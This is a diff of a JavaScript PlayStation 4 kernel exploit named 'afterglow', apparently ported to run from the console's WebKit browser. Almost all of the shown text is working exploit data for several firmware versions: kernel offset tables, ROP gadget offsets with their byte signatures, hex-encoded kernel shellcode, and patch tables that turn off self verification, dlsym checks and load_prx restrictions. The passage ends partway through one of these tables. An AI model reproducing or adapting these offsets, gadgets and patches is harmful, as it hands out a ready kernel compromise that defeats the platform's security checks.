@@ -1,25 +1,56 @@
 /*
-    afterglow -- PlayStation 4 kernel stage for firmware 14.00 / 14.02 / 14.04
-    Single-file SPGM build with kqueue / /dev/apm hygiene, notification helper, and cleanup.
+    afterglow -- PlayStation 4 kernel exploit for firmware 14.00
+    Port to the raw13 host (WebKit entry), from the Lua original.
+
+    Copyright (C) 2026 well0nez
+
+    This program is free software: you can redistribute it and/or modify
+    it under the terms of the GNU Affero General Public License as
+    published by the Free Software Foundation, either version 3 of the
+    License, or (at your option) any later version.
+
+    This program is distributed in the hope that it will be useful,
+    but WITHOUT ANY WARRANTY; without even the implied warranty of
+    MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
+    GNU Affero General Public License for more details.
+
+    You should have received a copy of the GNU Affero General Public License
+    along with this program.  If not, see <https://www.gnu.org/licenses/>.
+
+    Ported from the Lua original, which ran inside a game process. This
+    file runs from WebKit, where the heap is groomed by someone else and the
+    page can go away mid-chain -- see the handle teardown at the bottom.
+    probeAfterglow() answers whether a given process can carry the exploit
+    at all; it fires nothing and patches nothing.
+
+    What the host must provide, and raw13 does:
+      sc(num, ...args)      syscall, returns {lo, hi, i32}
+      bufAddr(arrayBuffer)  int64 address of the backing store
+      p.read1/4/8           read in this process
+      p.write1/4/8          write in this process
+      p.readInto(u8, at, n)
+      keepAlive             array, so our buffers survive the collector
+      mark(tag, detail)     log
+    A way to call native code is NOT needed.
 */
 
 import { int64 } from "./int64.js";
 
 const S = {
-  open: 5, close: 6, write: 4, ioctl: 54, mprotect: 74, socket: 97, setsockopt: 105,
+  open: 5, close: 6, ioctl: 54, mprotect: 74, socket: 97, setsockopt: 105,
   getuid: 24, kqueue: 362, kevent: 363, mmap: 477, thr_self: 432,
   getpid: 20, sysctl: 202, cpuset_getaffinity: 487,
   cpuset_setaffinity: 488, dynlib_get_list: 592, dynlib_get_info: 593,
 };
 
 const FIRMWARE = {
-  "14.00": {
-    anchor:    0x00e6c60,
-    swap_rbp:  0x0a80f68,
+  "14.04": {
+    anchor:    0x00e6c30,
+    swap_rbp:  0x0a81478,
     prison0:   0x111fa18,
     rootvnode: 0x2136e90,
-    padding:   0x0b39d98,
-    ghKmem:    0x0466540,
+    padding:   0x0b3a298,
+    ghKmem:    0x0466920,
   },
   "14.02": {
     anchor:    0x00e6c30,
@@ -29,13 +60,13 @@ const FIRMWARE = {
     padding:   0x0b3a298,
     ghKmem:    0x0466920,
   },
-  "14.04": {
-    anchor:    0x00e6c30,
-    swap_rbp:  0x0a81478,
+  "14.00": {
+    anchor:    0x00e6c60,
+    swap_rbp:  0x0a80f68,
     prison0:   0x111fa18,
     rootvnode: 0x2136e90,
-    padding:   0x0b3a298,
-    ghKmem:    0x0466920,
+    padding:   0x0b39d98,
+    ghKmem:    0x0466540,
   },
   "13.52": {
     anchor:    0x00e6c60,
@@ -45,21 +76,13 @@ const FIRMWARE = {
     padding:   0x0b39ad8,
     ghKmem:    0x0466290,
   },
-  "13.50": {
-    anchor:    0x00e6c20,
-    swap_rbp:  0x0a80838,
-    prison0:   0x111fa18,
-    rootvnode: 0x2136e90,
-    padding:   0x0b39658,
-    ghKmem:    0x0465e90,
-  },
-  "13.04": {
+  "13.00": {
     anchor:    0x00e6c20,
     swap_rbp:  0x0a803c8,
     prison0:   0x111fa18,
     rootvnode: 0x2136e90,
     padding:   0x0b39218,
-    ghKmem:    0x0465a50,
+    ghKmem:    0x0465a40,
   },
   "13.02": {
     anchor:    0x00e6c20,
@@ -69,37 +92,21 @@ const FIRMWARE = {
     padding:   0x0b39218,
     ghKmem:    0x0465a50,
   },
-  "13.00": {
+  "13.04": {
     anchor:    0x00e6c20,
     swap_rbp:  0x0a803c8,
     prison0:   0x111fa18,
     rootvnode: 0x2136e90,
     padding:   0x0b39218,
-    ghKmem:    0x0465a40,
+    ghKmem:    0x0465a50,
   },
-  "12.52": {
+  "13.50": {
     anchor:    0x00e6c20,
-    swap_rbp:  0x0a80248,
+    swap_rbp:  0x0a80838,
     prison0:   0x111fa18,
     rootvnode: 0x2136e90,
-    padding:   0x0b39098,
-    ghKmem:    0x0465a20,
-  },
-  "12.50": {
-    anchor:    0x00e6c20,
-    swap_rbp:  0x0a80248,
-    prison0:   0x111fa18,
-    rootvnode: 0x2136e90,
-    padding:   0x0b39098,
-    ghKmem:    0x0465a20,
-  },
-  "12.02": {
-    anchor:    0x00e6c20,
-    swap_rbp:  0x0a80188,
-    prison0:   0x111fa18,
-    rootvnode: 0x2136e90,
-    padding:   0x0b38fd8,
-    ghKmem:    0x04659e0,
+    padding:   0x0b39658,
+    ghKmem:    0x0465e90,
   },
   "12.00": {
     anchor:    0x00e6c20,
@@ -109,19 +116,44 @@ const FIRMWARE = {
     padding:   0x0b38fd8,
     ghKmem:    0x04659e0,
   },
+  "12.02": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a80188,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b38fd8,
+    ghKmem:    0x04659e0,
+  },
+  "12.50": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a80248,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b39098,
+    ghKmem:    0x0465a20,
+  },
+  "12.52": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a80248,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b39098,
+    ghKmem:    0x0465a20,
+  },
 };
 
 let K = null;
 
+/* offsets into libSceLibcInternal, with the bytes that must be found there */
 const GADGETS = {
-  pivot:  [0x0d2812, "488b67385fc3"],
+  pivot:  [0x0d2812, "488b67385fc3"],   /* mov rsp,[rdi+0x38] ; pop rdi ; ret */
   rdi:    [0x0a6bae, "5fc3"],
   rsi:    [0x095560, "5ec3"],
   rdx:    [0x04e6d2, "5ac3"],
   rcx:    [0x0943ee, "59c3"],
-  store:  [0x041ceb, "488907c3"],
-  load:   [0x0120b1, "488b07c3"],
-  load8:  [0x057fae, "488b4008c3"],
+  store:  [0x041ceb, "488907c3"],       /* mov [rdi],rax ; ret */
+  load:   [0x0120b1, "488b07c3"],       /* mov rax,[rdi] ; ret */
+  load8:  [0x057fae, "488b4008c3"],     /* mov rax,[rax+8] ; ret */
   add:    [0x0aaf8b, "4801f8c3"],
   sub:    [0x0275b4, "4829f8c3"],
   shr:    [0x0a9ba2, "48d3e8c3"],
@@ -147,23 +179,17 @@ const TUNE = {
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
 
 const BOOTSTRAP_TABLE = {
-  "14.00":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
-    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
-    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-    + "488991882d1001c781ac2d100101000000c681daaa1f0037c681ddaa1f00370f"
-    + "20c0480d000001000f22c031c0c3",
-  "14.02":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
-    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
-    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-    + "488991882d1001c781ac2d100101000000c681daae1f0037c681ddae1f00370f"
-    + "20c0480d000001000f22c031c0c3",
   "14.04":
       "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
     + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
     + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
     + "488991882d1001c781ac2d100101000000c681daae1f0037c681ddae1f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "14.00":
+      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c681daaa1f0037c681ddaa1f00370f"
     + "20c0480d000001000f22c031c0c3",
   "13.52":
       "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
@@ -171,69 +197,65 @@ const BOOTSTRAP_TABLE = {
     + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
     + "488991882d1001c781ac2d100101000000c6813aa81f0037c6813da81f00370f"
     + "20c0480d000001000f22c031c0c3",
-  "13.50":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
-    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
-    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-    + "488991882d1001c781ac2d100101000000c6819aa71f0037c6819da71f00370f"
-    + "20c0480d000001000f22c031c0c3",
-  "13.04":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
-    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
-    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-    + "488991882d1001c781ac2d100101000000c6818aa71f0037c6818da71f00370f"
-    + "20c0480d000001000f22c031c0c3",
-  "13.02":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
-    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
-    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-    + "488991882d1001c781ac2d100101000000c6818aa71f0037c6818da71f00370f"
-    + "20c0480d000001000f22c031c0c3",
   "13.00":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
     + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
     + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
     + "488991882d1001c781ac2d100101000000c6817aa71f0037c6817da71f00370f"
     + "20c0480d000001000f22c031c0c3",
-  "12.52":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+  "13.02":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
     + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
     + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-    + "488991882d1001c781ac2d100101000000c6815aa71f0037c6815da71f00370f"
+    + "488991882d1001c781ac2d100101000000c6818aa71f0037c6818da71f00370f"
     + "20c0480d000001000f22c031c0c3",
-  "12.50":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+  "13.04":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
     + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
     + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-    + "488991882d1001c781ac2d100101000000c6815aa71f0037c6815da71f00370f"
+    + "488991882d1001c781ac2d100101000000c6818aa71f0037c6818da71f00370f"
     + "20c0480d000001000f22c031c0c3",
-  "12.02":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+  "13.50":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
     + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
     + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-    + "488991882d1001c781ac2d100101000000c6811aa71f0037c6811da71f00370f"
+    + "488991882d1001c781ac2d100101000000c6819aa71f0037c6819da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "14.02":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c681daae1f0037c681ddae1f00370f"
     + "20c0480d000001000f22c031c0c3",
   "12.00":
-      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
     + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
     + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
     + "488991882d1001c781ac2d100101000000c6811aa71f0037c6811da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "12.02":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6811aa71f0037c6811da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "12.50":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6815aa71f0037c6815da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "12.52":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6815aa71f0037c6815da71f00370f"
     + "20c0480d000001000f22c031c0c3",
 };
 
 let BOOTSTRAP = null;
-let FW_KEY = "";
 
-function detectFirmware(ctx) {
-  if (ctx && ctx.fw && FIRMWARE[ctx.fw]) return ctx.fw;
-  if (typeof window !== "undefined" && window.ps4Fw && FIRMWARE[window.ps4Fw]) {
-    return window.ps4Fw;
-  }
-  const ua = (typeof navigator !== "undefined" && navigator.userAgent) || "";
-  const m = ua.match(/PlayStation 4[ /](\d+\.\d+)/i);
-  if (m && FIRMWARE[m[1]]) return m[1];
-  return ctx && ctx.fw ? ctx.fw : "";
-}
+let FW_KEY = "";
 
 function setFirmware(fw) {
   const f = FIRMWARE[fw];
@@ -248,213 +270,215 @@ function setFirmware(fw) {
 }
 
 const PATCH_TABLE = {
-  "14.00": [
-    [0x0000acd, "eb",       "bcopy"],
-    [0x02bd79d, "eb",       "bzero"],
-    [0x02bd7e1, "eb",       "pagezero"],
-    [0x02bd85d, "eb",       "memcpy"],
-    [0x02bd8a1, "eb",       "pagecopy"],
-    [0x02bda4d, "eb",       "copyin"],
-    [0x02bdefd, "eb",       "copyinstr"],
-    [0x02bdfcd, "eb",       "copystr"],
-    [0x01b7a43, "eb04",     "dlsym, first check"],
-    [0x01b7a53, "eb04",     "dlsym, second check"],
-    [0x01b7a73, "90e9",     "dlsym, nop and jump"],
-    [0x01b7504, "90e9",     "load_prx"],
-    [0x01b7ab8, "90e93c01", "dlsym, open it to every caller"],
-    [0x0628684, "eb00",     "self verification"],
-    [0x0628f6f, "eb00",     "delayed panic on suspend"],
-  ],
-  "14.02": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bda9d, "eb",        "bzero"],
-    [0x02bdae1, "eb",        "pagezero"],
-    [0x02bdb5d, "eb",        "memcpy"],
-    [0x02bdba1, "eb",        "pagecopy"],
-    [0x02bdd4d, "eb",        "copyin"],
-    [0x02be1fd, "eb",        "copyinstr"],
-    [0x02be2cd, "eb",        "copystr"],
-    [0x01b7c63, "eb04",      "dlsym, first check"],
-    [0x01b7c73, "eb04",      "dlsym, second check"],
-    [0x01b7c93, "90e9",      "dlsym, nop and jump"],
-    [0x01b7724, "90e9",      "load_prx"],
-    [0x01b7cd8, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0628b04, "eb00",      "self verification"],
-    [0x06293ef, "eb00",      "delayed panic on suspend"],
-  ],
   "14.04": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bda9d, "eb",        "bzero"],
-    [0x02bdae1, "eb",        "pagezero"],
-    [0x02bdb5d, "eb",        "memcpy"],
-    [0x02bdba1, "eb",        "pagecopy"],
-    [0x02bdd4d, "eb",        "copyin"],
-    [0x02be1fd, "eb",        "copyinstr"],
-    [0x02be2cd, "eb",        "copystr"],
-    [0x01b7c63, "eb04",      "dlsym, first check"],
-    [0x01b7c73, "eb04",      "dlsym, second check"],
-    [0x01b7c93, "90e9",      "dlsym, nop and jump"],
-    [0x01b7724, "90e9",      "load_prx"],
-    [0x01b7cd8, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0628b04, "eb00",      "self verification"],
-    [0x06293ef, "eb00",      "delayed panic on suspend"],
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bda9d, "eb",        "bzero"],
+  [0x02bdae1, "eb",        "pagezero"],
+  [0x02bdb5d, "eb",        "memcpy"],
+  [0x02bdba1, "eb",        "pagecopy"],
+  [0x02bdd4d, "eb",        "copyin"],
+  [0x02be1fd, "eb",        "copyinstr"],
+  [0x02be2cd, "eb",        "copystr"],
+  [0x01b7c63, "eb04",      "dlsym, first check"],
+  [0x01b7c73, "eb04",      "dlsym, second check"],
+  [0x01b7c93, "90e9",      "dlsym, nop and jump"],
+  [0x01b7724, "90e9",      "load_prx"],
+  [0x01b7cd8, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0628b04, "eb00",      "self verification"],
+  [0x06293ef, "eb00",      "delayed panic on suspend"],
+  ],
+  "14.00": [
+  [0x0000acd, "eb",       "bcopy"],
+  [0x02bd79d, "eb",       "bzero"],
+  [0x02bd7e1, "eb",       "pagezero"],
+  [0x02bd85d, "eb",       "memcpy"],
+  [0x02bd8a1, "eb",       "pagecopy"],
+  [0x02bda4d, "eb",       "copyin"],
+  [0x02bdefd, "eb",       "copyinstr"],
+  [0x02bdfcd, "eb",       "copystr"],
+  [0x01b7a43, "eb04",     "dlsym, first check"],
+  [0x01b7a53, "eb04",     "dlsym, second check"],
+  [0x01b7a73, "90e9",     "dlsym, nop and jump"],
+  [0x01b7504, "90e9",     "load_prx"],
+  [0x01b7ab8, "90e93c01", "dlsym, open it to every caller"],
+  [0x0628684, "eb00",     "self verification"],
+  [0x0628f6f, "eb00",     "delayed panic on suspend"],
   ],
   "13.52": [
-    [0x0000acd, "eb",       "bcopy"],
-    [0x02bd4ed, "eb",       "bzero"],
-    [0x02bd531, "eb",       "pagezero"],
-    [0x02bd5ad, "eb",       "memcpy"],
-    [0x02bd5f1, "eb",       "pagecopy"],
-    [0x02bd79d, "eb",       "copyin"],
-    [0x02bdc4d, "eb",       "copyinstr"],
-    [0x02bdd1d, "eb",       "copystr"],
-    [0x01b77a3, "eb04",     "dlsym, first check"],
-    [0x01b77b3, "eb04",     "dlsym, second check"],
-    [0x01b77d3, "90e9",     "dlsym, nop and jump"],
-    [0x01b7264, "90e9",     "load_prx"],
-    [0x01b7818, "90e93c01", "dlsym, open it to every caller"],
-    [0x06283c4, "eb00",     "self verification"],
-    [0x0628caf, "eb00",     "delayed panic on suspend"],
-  ],
-  "13.50": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bd44d, "eb",        "bzero"],
-    [0x02bd491, "eb",        "pagezero"],
-    [0x02bd50d, "eb",        "memcpy"],
-    [0x02bd551, "eb",        "pagecopy"],
-    [0x02bd6fd, "eb",        "copyin"],
-    [0x02bdbad, "eb",        "copyinstr"],
-    [0x02bdc7d, "eb",        "copystr"],
-    [0x01b7703, "eb04",      "dlsym, first check"],
-    [0x01b7713, "eb04",      "dlsym, second check"],
-    [0x01b7733, "90e9",      "dlsym, nop and jump"],
-    [0x01b71c4, "90e9",      "load_prx"],
-    [0x01b7778, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0627fc4, "eb00",      "self verification"],
-    [0x06288af, "eb00",      "delayed panic on suspend"],
-  ],
-  "13.04": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bd43d, "eb",        "bzero"],
-    [0x02bd481, "eb",        "pagezero"],
-    [0x02bd4fd, "eb",        "memcpy"],
-    [0x02bd541, "eb",        "pagecopy"],
-    [0x02bd6ed, "eb",        "copyin"],
-    [0x02bdb9d, "eb",        "copyinstr"],
-    [0x02bdc6d, "eb",        "copystr"],
-    [0x01b76f3, "eb04",      "dlsym, first check"],
-    [0x01b7703, "eb04",      "dlsym, second check"],
-    [0x01b7723, "90e9",      "dlsym, nop and jump"],
-    [0x01b71b4, "90e9",      "load_prx"],
-    [0x01b7768, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0627b84, "eb00",      "self verification"],
-    [0x062846f, "eb00",      "delayed panic on suspend"],
-  ],
-  "13.02": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bd43d, "eb",        "bzero"],
-    [0x02bd481, "eb",        "pagezero"],
-    [0x02bd4fd, "eb",        "memcpy"],
-    [0x02bd541, "eb",        "pagecopy"],
-    [0x02bd6ed, "eb",        "copyin"],
-    [0x02bdb9d, "eb",        "copyinstr"],
-    [0x02bdc6d, "eb",        "copystr"],
-    [0x01b76f3, "eb04",      "dlsym, first check"],
-    [0x01b7703, "eb04",      "dlsym, second check"],
-    [0x01b7723, "90e9",      "dlsym, nop and jump"],
-    [0x01b71b4, "90e9",      "load_prx"],
-    [0x01b7768, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0627b84, "eb00",      "self verification"],
-    [0x062846f, "eb00",      "delayed panic on suspend"],
+  [0x0000acd, "eb",       "bcopy"],
+  [0x02bd4ed, "eb",       "bzero"],
+  [0x02bd531, "eb",       "pagezero"],
+  [0x02bd5ad, "eb",       "memcpy"],
+  [0x02bd5f1, "eb",       "pagecopy"],
+  [0x02bd79d, "eb",       "copyin"],
+  [0x02bdc4d, "eb",       "copyinstr"],
+  [0x02bdd1d, "eb",       "copystr"],
+  [0x01b77a3, "eb04",     "dlsym, first check"],
+  [0x01b77b3, "eb04",     "dlsym, second check"],
+  [0x01b77d3, "90e9",     "dlsym, nop and jump"],
+  [0x01b7264, "90e9",     "load_prx"],
+  [0x01b7818, "90e93c01", "dlsym, open it to every caller"],
+  [0x06283c4, "eb00",     "self verification"],
+  [0x0628caf, "eb00",     "delayed panic on suspend"],
   ],
   "13.00": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bd42d, "eb",        "bzero"],
-    [0x02bd471, "eb",        "pagezero"],
-    [0x02bd4ed, "eb",        "memcpy"],
-    [0x02bd531, "eb",        "pagecopy"],
-    [0x02bd6dd, "eb",        "copyin"],
-    [0x02bdb8d, "eb",        "copyinstr"],
-    [0x02bdc5d, "eb",        "copystr"],
-    [0x01b76e3, "eb04",      "dlsym, first check"],
-    [0x01b76f3, "eb04",      "dlsym, second check"],
-    [0x01b7713, "90e9",      "dlsym, nop and jump"],
-    [0x01b71a4, "90e9",      "load_prx"],
-    [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0627b84, "eb00",      "self verification"],
-    [0x062846f, "eb00",      "delayed panic on suspend"],
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd42d, "eb",        "bzero"],
+  [0x02bd471, "eb",        "pagezero"],
+  [0x02bd4ed, "eb",        "memcpy"],
+  [0x02bd531, "eb",        "pagecopy"],
+  [0x02bd6dd, "eb",        "copyin"],
+  [0x02bdb8d, "eb",        "copyinstr"],
+  [0x02bdc5d, "eb",        "copystr"],
+  [0x01b76e3, "eb04",      "dlsym, first check"],
+  [0x01b76f3, "eb04",      "dlsym, second check"],
+  [0x01b7713, "90e9",      "dlsym, nop and jump"],
+  [0x01b71a4, "90e9",      "load_prx"],
+  [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b84, "eb00",      "self verification"],
+  [0x062846f, "eb00",      "delayed panic on suspend"],
   ],
-  "12.52": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bd40d, "eb",        "bzero"],
-    [0x02bd451, "eb",        "pagezero"],
-    [0x02bd4cd, "eb",        "memcpy"],
-    [0x02bd511, "eb",        "pagecopy"],
-    [0x02bd6bd, "eb",        "copyin"],
-    [0x02bdb6d, "eb",        "copyinstr"],
-    [0x02bdc3d, "eb",        "copystr"],
-    [0x01b76e3, "eb04",      "dlsym, first check"],
-    [0x01b76f3, "eb04",      "dlsym, second check"],
-    [0x01b7713, "90e9",      "dlsym, nop and jump"],
-    [0x01b71a4, "90e9",      "load_prx"],
-    [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0627b34, "eb00",      "self verification"],
-    [0x062841f, "eb00",      "delayed panic on suspend"],
+  "13.02": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd43d, "eb",        "bzero"],
+  [0x02bd481, "eb",        "pagezero"],
+  [0x02bd4fd, "eb",        "memcpy"],
+  [0x02bd541, "eb",        "pagecopy"],
+  [0x02bd6ed, "eb",        "copyin"],
+  [0x02bdb9d, "eb",        "copyinstr"],
+  [0x02bdc6d, "eb",        "copystr"],
+  [0x01b76f3, "eb04",      "dlsym, first check"],
+  [0x01b7703, "eb04",      "dlsym, second check"],
+  [0x01b7723, "90e9",      "dlsym, nop and jump"],
+  [0x01b71b4, "90e9",      "load_prx"],
+  [0x01b7768, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b84, "eb00",      "self verification"],
+  [0x062846f, "eb00",      "delayed panic on suspend"],
   ],
-  "12.50": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bd40d, "eb",        "bzero"],
-    [0x02bd451, "eb",        "pagezero"],
-    [0x02bd4cd, "eb",        "memcpy"],
-    [0x02bd511, "eb",        "pagecopy"],
-    [0x02bd6bd, "eb",        "copyin"],
-    [0x02bdb6d, "eb",        "copyinstr"],
-    [0x02bdc3d, "eb",        "copystr"],
-    [0x01b76e3, "eb04",      "dlsym, first check"],
-    [0x01b76f3, "eb04",      "dlsym, second check"],
-    [0x01b7713, "90e9",      "dlsym, nop and jump"],
-    [0x01b71a4, "90e9",      "load_prx"],
-    [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0627b34, "eb00",      "self verification"],
-    [0x062841f, "eb00",      "delayed panic on suspend"],
+  "13.04": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd43d, "eb",        "bzero"],
+  [0x02bd481, "eb",        "pagezero"],
+  [0x02bd4fd, "eb",        "memcpy"],
+  [0x02bd541, "eb",        "pagecopy"],
+  [0x02bd6ed, "eb",        "copyin"],
+  [0x02bdb9d, "eb",        "copyinstr"],
+  [0x02bdc6d, "eb",        "copystr"],
+  [0x01b76f3, "eb04",      "dlsym, first check"],
+  [0x01b7703, "eb04",      "dlsym, second check"],
+  [0x01b7723, "90e9",      "dlsym, nop and jump"],
+  [0x01b71b4, "90e9",      "load_prx"],
+  [0x01b7768, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b84, "eb00",      "self verification"],
+  [0x062846f, "eb00",      "delayed panic on suspend"],
   ],
-  "12.02": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bd3cd, "eb",        "bzero"],
-    [0x02bd411, "eb",        "pagezero"],
-    [0x02bd48d, "eb",        "memcpy"],
-    [0x02bd4d1, "eb",        "pagecopy"],
-    [0x02bd67d, "eb",        "copyin"],
-    [0x02bdb2d, "eb",        "copyinstr"],
-    [0x02bdbfd, "eb",        "copystr"],
-    [0x01b76a3, "eb04",      "dlsym, first check"],
-    [0x01b76b3, "eb04",      "dlsym, second check"],
-    [0x01b76d3, "90e9",      "dlsym, nop and jump"],
-    [0x01b7164, "90e9",      "load_prx"],
-    [0x01b7718, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0627af4, "eb00",      "self verification"],
-    [0x06283df, "eb00",      "delayed panic on suspend"],
+  "13.50": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd44d, "eb",        "bzero"],
+  [0x02bd491, "eb",        "pagezero"],
+  [0x02bd50d, "eb",        "memcpy"],
+  [0x02bd551, "eb",        "pagecopy"],
+  [0x02bd6fd, "eb",        "copyin"],
+  [0x02bdbad, "eb",        "copyinstr"],
+  [0x02bdc7d, "eb",        "copystr"],
+  [0x01b7703, "eb04",      "dlsym, first check"],
+  [0x01b7713, "eb04",      "dlsym, second check"],
+  [0x01b7733, "90e9",      "dlsym, nop and jump"],
+  [0x01b71c4, "90e9",      "load_prx"],
+  [0x01b7778, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627fc4, "eb00",      "self verification"],
+  [0x06288af, "eb00",      "delayed panic on suspend"],
+  ],
+  "14.02": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bda9d, "eb",        "bzero"],
+  [0x02bdae1, "eb",        "pagezero"],
+  [0x02bdb5d, "eb",        "memcpy"],
+  [0x02bdba1, "eb",        "pagecopy"],
+  [0x02bdd4d, "eb",        "copyin"],
+  [0x02be1fd, "eb",        "copyinstr"],
+  [0x02be2cd, "eb",        "copystr"],
+  [0x01b7c63, "eb04",      "dlsym, first check"],
+  [0x01b7c73, "eb04",      "dlsym, second check"],
+  [0x01b7c93, "90e9",      "dlsym, nop and jump"],
+  [0x01b7724, "90e9",      "load_prx"],
+  [0x01b7cd8, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0628b04, "eb00",      "self verification"],
+  [0x06293ef, "eb00",      "delayed panic on suspend"],
   ],
   "12.00": [
-    [0x0000acd, "eb",        "bcopy"],
-    [0x02bd3cd, "eb",        "bzero"],
-    [0x02bd411, "eb",        "pagezero"],
-    [0x02bd48d, "eb",        "memcpy"],
-    [0x02bd4d1, "eb",        "pagecopy"],
